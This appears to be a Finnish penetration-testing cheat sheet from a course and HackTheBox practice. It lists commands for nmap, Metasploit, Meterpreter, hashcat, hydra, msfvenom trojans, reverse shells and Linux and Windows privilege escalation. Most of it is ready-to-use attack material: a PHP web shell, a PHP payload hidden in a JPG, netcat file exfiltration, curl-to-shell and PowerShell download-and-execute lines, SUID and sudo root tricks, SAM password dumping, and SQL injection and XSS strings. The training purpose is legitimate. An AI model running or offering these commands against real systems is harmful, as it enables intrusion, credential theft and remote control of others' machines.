+ip route				: Tarkasta maali verkko
+ipcalc 10.0.0.0				: Laske mahdolliset kohteet
+hostname -I				: Oman koneen IPt
+
+man nmap								: Nmap ohjeet
+nmap -n -vvv 10.10.10.1-254 --top-ports 10 > 1portscan.txt		: Koko alueen scannaus top10 portit
+nmap -n -sV -sC -Pn 10.10.10.10 > 10portscan.txt			: Yhden koneen scannaus + scripti scan
+nmap -sC -sV -oA tiedostonnimi 10.10.10.10				: Tekee txt tiedoston nmapin kautta
+nmap -p- -oA tiedostonimi 10.10.10.10					: 
+nmap -T4 -p- -A 10.10.10.10 -oA tiedostonimi				: Fast exec scan 1-65555 portit ja vie tiedostoon
+nmap -n 10.10.10.1 -p 80,443						: scannaa ip alueen portit 80 ja 443m
+
+-sV                                     : Bannerit eli versiotiedot
+-oA nimi				: Tekee suoraan tiedostot scannauksien tiedoista
+-sU					: UDP
+-Pn                                     : no ping
+--top-ports 10                          : Skanna 10 suosituinta porttia
+-sC					: Scripti skannaus
+
+________________________________________________________________________________________________________________________________
+** METASPLOIT **
+msfdb init              : Ajetaan kerran
+msf                     : Kaikki komennolt alkaa
+msfconsole              : Avaa Metasploit 5 konsolin
+help                    : Avaa helpin
+db_nmap localhost       : Nmap metasploitissa
+db_nmap help            : Help sivu nmapille
+hosts                   : Kaikki hostit
+services --up           : Kaikki servicet tietokannasta --up poistaa filtered
+search node.js          : etsii
+searchsploit ftp        : Etsii exploiteja
+use linkki              : Kaytetaan avaamaan exploit
+--help                  : help flag esim services komentoon
+msfpc|less --raw
+-R                      : Vaarallinen flagi RHOST asettaa kaikki tiedoston koneet maaliksi
+set                     : Listaa RHOST maalit
+set RHOSTS 10.0.0.0     : Yli ajaa RHOST tiedoston yhdella maalilla
+
+________________________________________________________________________________________________________________________________
+** METERPRETER **
+install metaspoit-framework                     : Paivittaa explotit metasploitiin
+vagrant rapid7                                  : vagrant tiedoston nimi
+nano vagrantfile copy paste kurssi sivulta      :
+vagrant up                                      : Avaa vagrantfilen kautta koneen
+ip route                                        : Nayttaa ip aluetta
+ipcalc                                          : Laskee IP alueen
+-sn ip -n -sV                                   : nmap lippuja
+set RHOSTS ip                                   : Maalitaulu koneen IP
+
+search vsftp                                    : Etsii haavoituvuuksia
+use /kansio/kansio/                             : Kayttaa haavoituvuutta nimenmukaan
+back ja options                                 : valintoja use:ssa
+show payloads                                   : nayttaa payloadit
+set payload cmd/unix/                           : explotin valinta
+exploit                                         : Lahettaa exploit paketin
+
+help                                            : Antaa eri toimintoja
+background                                      : Vie session taustalle
+sessions numero                                 : Avaa session taustalta
+set SESSION 1                                   : Targettaa session numeron mukaan
+search upgrade                                  : Etsii ylennys toimintoa
+use /kansio                                     : Kayttaa ylennys toimintia set sessioon
+meterpreter                                     : Hyva terminaali ohjelmisto
+exloit                                          : Lahetaa ylennys pyynnon Sessioon
+
+MeterPreter: download /file/path		: Lataa tiedostoja target koneesta
+MeterPreter: upload /file/path			: Lataa tiedostoja target koneelle
+search -f *.hakusana				: Etsii tiedostoja
+
+________________________________________________________________________________________________________________________________
+** HASHCAT **
+hashcat -m --force /root/hash/md5.txt /usr/share/wordlists/fasttrack.txt        : hc md5 esim
+--show                                                                          : Jos salasana jo crackatty
+echo -n 'salasana' | md5sum | tee -a tiedosto.txt                               : Ei ylikirjoita vaan jatkaa tiedostoa
+echo -n encyptedpass | base64 -d						: Base64 decryption
+tar -xvf                                                                        : Avaa tar tiedostoja
+gunzip rockyou.txt.gz                                                           : Zippaa tiedoston
+unzip rockyou.txt                                                               : Unzippaa tiedoston
+free 50000 words terokarvinen                                                   : Sanalista suomi eng
+grep user /etc/shadow                                                           : Linux salasana esim sha512
+$6$                                                                             : Kertoo salauksen
+hashcat -m 1800 -a 0 '$6$'ifuhwapuifh sanalista                                 : hc esim sha512
+man crypt                                                                       : $6$ merkki salauksen tarkoitus
+s                                                                               : Nakee eteenpain scannauksen aikana
+
+________________________________________________________________________________________________________________________________
+** THCHYDRA **
+cewl -w savefile.txt -d 3 -m 5 http://10.10.10.10/people/	: Sanalistan luonti min 5 kirjain ja 3sivua alueesta
+
+hydra -l user -P sanalista 10.10.10.10 -t 4 ssh -V              : SSH:n kautta yrittaa aravata tietyn kayytajan salasanaa
+hydra -L loginuserfile                                          : Kokeilee kaikilla kayttajilla jotka sanalistassa
+systemctl restart ssh                                           : Jos ei toimi restart
+hydra http form                                                 : Googlesta loytaa web formeihin esimerkkeja
+
+________________________________________________________________________________________________________________________________
+** EYEWITNESS **
+eyewitness -f /root/ey/hosts            : EyeWitness toiminto hosts tiedostoon tarvitaan domain tai ip
+--web --prepend-https                   : Liput jotka hakee webbisivusta myos https
+hosts                                   : Listataan kansioon hostnimi tai ip
+
+________________________________________________________________________________________________________________________________
+** MSFVENOM **
+msfvenom --list payloads | grep -i linux        : Hakee hyotykuormia
+msfvenom --list formats
+msfvenom --payload linux/x64/meterpreter/reverse_tcp LHOST=127.0.0.1 -f elf -o troijan
+
+file troijan
+search multi handler
+use exploit/multi/handler
+options
+set payload linux/x64 meter....
+set LHOST 127.0.0.1
+exploit
+./troyan
+fg
+
+________________________________________________________________________________________________________________________________
+** REVERSE SHELL **
+<?php echo system($_REQUEST['fun']); ?>						: Koodin toimivuus testi
+?fun=whoami									: Selaimessa tiedoston peraan
+
+python -m SimpleHTTPServer 9911							: Lataus serveri
+wget 10.10.10.10:9911/filename.php -O /dev/shm/.name.php			: Tiedoston lataus selaimella
+nc -vnlp 5553									: Reverse shell pyynto omalle koneelle
+
+python3 -c 'import pty;pty.spawn("/bin/bash")'					: tty shell
+python -m 'import pty;pty.spawn("/bin/bash")'					: tty shell vanha versio
+CTRL+Z										: Vie taustalle
+stty -a										: Tab mod paalle
+stty raw -echo									: Ajetaan echon kautta omalta koneelta
+fg										: Ohjelma taustalta takaisin
+stty rows 49									: 49 tty riveja
+stty cols 185									: 185 tty kolumneja
+
+nc -vlp 5553 > testfile.txt                                                     : Tiedoston lataus netcatilla
+nc 10.10.10.10 5333 < downloadfile.txt                                          : Tiedoston vienti toiselle koneelle nclla
+
+exiftool -Comment='<?php echo "<pre>"; system($_GET['fun']); ?>' silver.jpg	: JPG kuva php funktiolla
+mv silver.jpg silver.php.jpg							: Nimen vaihto .php.jpg tiedostoksi
+
+XSS : <script>alert(document.domain)</script>
+
+________________________________________________________________________________________________________________________________
+** PRIVESC **
+LinPeas								: PrivEsc scanneri
+LinEnum								: PrivEsc scanneri
+pspy64s								: CRON job scanneri
+
+LinPeas ajaminen koneella jossa ei ole julkista verkkoa
+curl -L LINPEASGITHUB > linpeas.sh  				: Omalle koneelle lataus
+python3 -m http.server 9911					: Palvelin auki omalle koneelle
+curl -L IP:9911/linpeas.sh | sh					: Ajaa ohjelman yhteydessä olevasta koneesta
+
+
+python3 -m http.server 9911					: Lataus serveri portti 9911
+curl 10.10.10.10/LinEnum/LinEnum.sh | bash			: Python http palvelimelta suoraan portti 80
+wget 10.10.10.10:9911/linenum.sh -O /dev/shm/.linenum.sh	: wget linenum simplepython palvelimesta
+wget 10.10.10.10:9911/winpeas.exe -O ./winpeas.exe		: wget winpeas nykyiseen kansioon
+wget 10.10.10.10:9911/linpeas.sh -O /dev/shm/.linpeas.sh	: wget linenum simplepython palvelimesta
+
+SUID
+find / -perm /4000 2>/dev/null					: Etsii set uid tiedostoja kaikki ohjelmat 
+rwsr-sr-x 1 root root						: Voidaan vaihtaa id root kayttajaan ja ajaa. term punainen
+
+cat /proc/net/tcp						: Nayttaa portit joita palvelin kuuntelee
+int(0x0016)							: Python tulkilla portit oikeaan muotton esim 22ssh = 0016
+
+cp /bin/bash /tmp/bash && chmod u+s /tmp/bash			: Cron jobista root oikeudet
+/temp/bash -p							: Bashing avaus rootilla
+
+getent group							: Kayttajien ryhmat groups
+sudo -u root /kansio/tiedosto					: Sudo oikeus ilman salasanaa ajetaan toisella kayttajalla
+uname -a							: Linux versio komento
+ps aux | grep root						: root oikeuden ohjelmien haku
+sudo -l								: Sudotus oikeudet
+
+sudo -l Priv esc esimerkki:
+User may run the following commands on environment:
+    (ALL) /usr/bin/systeminfo
+Komenoilla:
+echo 'bash -i' > /tmp/rootme
+chmod +x /tmp/rootme
+sudo BASH_ENV=/tmp/rootme /usr/bin/systeminfo
+
+
+sudo -u user bash						: Sudo toisella kayttajalla
+sudo su								: Super User kirjautuminen
+sudo awk 'BEGIN {system("/bin/sh")}'				: Root user awklla
+find / -perm -4000 2>/dev/null					: Etsii tiedostoja 4000 oikeudella
+openssl passwd -h						: Salasanan luonti passwd tiedostoon -h salasana parametrit
+
+________________________________________________________________________________________________________________________________
+** VIRTUALHOSTSCAN **
+wfuzz -H "Host: FUZZ.htb" -w ./wordlist -u http://10.10.10.10/		: Hakee virtualhostia .htb alueesta
+wpscan --url http://localhost --enumerate u,ap,tt,t | tee teksti.txt	: Scanneri wordpress sivuille
+
+________________________________________________________________________________________________________________________________
+** BURPESUITE **
+Port:8080			: Proxyyn portti
+CTRL+r				: Intersept lahetetaan Repeaterille
+CTRL+u				: URL encoding jos omat komennot ei toimi
+CTRL+SHIFT+u			: URL decode jotta saadaan luettavaan muotoon takaisin
+sudo tcpdump -i tun0 icmp	: Takaisin pain pingaukseen
+
+________________________________________________________________________________________________________________________________
+** SQL **
+username=admin' or 1+1--+	: Perus injectio testi ' jalkeen
+sqlmap				: Kali ohjelma Sql injektio testaukseen
+
+________________________________________________________________________________________________________________________________
+** VIM **
+:q!				: Lopetus
+:w!				: Tallennus
+export TERM=screen		: Jos nuolilla ei voi liikkua vimissa
+
+________________________________________________________________________________________________________________________________
+** ELASTICSEARCH **
+curl localhost:9200/_cat/indices?v					: Hakee elasticsearchiin tallennetut indexit
+curl -s localhost:9200/filebeat/_search?size=10000			: Hakee indexin mukaan tiedot max size 10k
+cat filebeat.json | jq							: Json data luettavaan muotoon
+cat filebeat.txt | python -mjson.tool | tee filebeat.txt		: Muuntaa koko teksti tiedoston json muotoon
+grep 'apache' filename.txt > file.json					: Grep filter apache sanalla
+
+Elasticsearchdump							: Githubissa ohjelma, joka hakee tietoja
+
+________________________________________________________________________________________________________________________________
+** WINDOWS **
+exec | c:\Windows\SysNative\WindowsPowershell\v1.0\powershell.exe					: PS valitseminen
+IEX(New-Object Net.WebClient).downloadString('http://10.10.10.10:PORTTI/Invoke-PowerShellTcp.ps1')	: Avaa/lataa
+IEX(New-Object Net.WebClient).downloadString('http://10.10.10.10:PORTTI/Sherlock.ps1')			: Sherlock PS
+
+Get-ComputerInfo | select WindowsProductName, WindowsVersion, OsHardwareAbstractionLayer		: Versio tiedot
+
+systeminfo					: Powershell komento, joka antaa tietoja jarjestelmasta
+/Windows/System32/config/SAM			: Salasana tiedosto windowsille
+pwdump SYSTEM SAM > /kansio/.txt		: Dumpaa salasa hashit luottavaan muotoon
+hashcat -v -m 1000 windowshash rockyou.txt	: SAM hash crackaus
+
+
+
+SSL public/private key varastaminen tiedostosta:
+openssl pkcs12 -in filename.pfx -nocerts -nodes -out key.pem
+openssl pkcs12 -in filename.pfx -out cert.pem
+evil-winrm -S -c ./cert.pem -k ./key.pem -i 10.10.10.10
+
+evil-winrm -u user -p password -i 10.10.10.10	:	Evil-winrm github: remote Linux --> Windows
+
+!!! Penetration Testing kohdan kaytetyt menetelmat ovat vaarin kaytettyna laittomia, kayta omalla vastuulla. !!!
+
+________________________________________________________________________________________________________________________________
+USEFULL LINKS:
+https://gtfobins.github.io/
+http://pentestmonkey.net/
+https://github.com/carlospolop/privilege-escalation-awesome-scripts-suite
+
+
+SOURCES:
+Pohjana Tero Karvinen 2019: Penetration Testing kurssi, http://terokarvinen.com
+Ippsec youtube HackTheBox series, https://www.youtube.com/channel/UCa6eh7gCkpPo5XXUDfygQQA
+Priv Escalation from sudo, https://www.andreafortuna.org/2018/05/16/exploiting-sudo-for-linux-privilege-escalation/
+
+________________________________________________________________________________________________________________________________
+
+********************************************************************************************************************************
+********************************************************************************************************************************
+
+https://github.com/Dunttus			:	Github
+https://ailogs.design.blog/blog-feed/		:	AIBlog
+https://hakala412609737.wordpress.com/		:	ELKBlog
+https://hakalawindows.wordpress.com/blog-2/	:	WindowsBlog
+https://jonihakala.home.blog/blog-feed/		:	GoogleCloudBlog
+https://jonihakala208450670.wordpress.com/	:	SALTBlog
+https://hakala.home.blog/			:	PentestBlog
+https://hakala690012106.wordpress.com/blog/	:	LinuxBlog
+
+
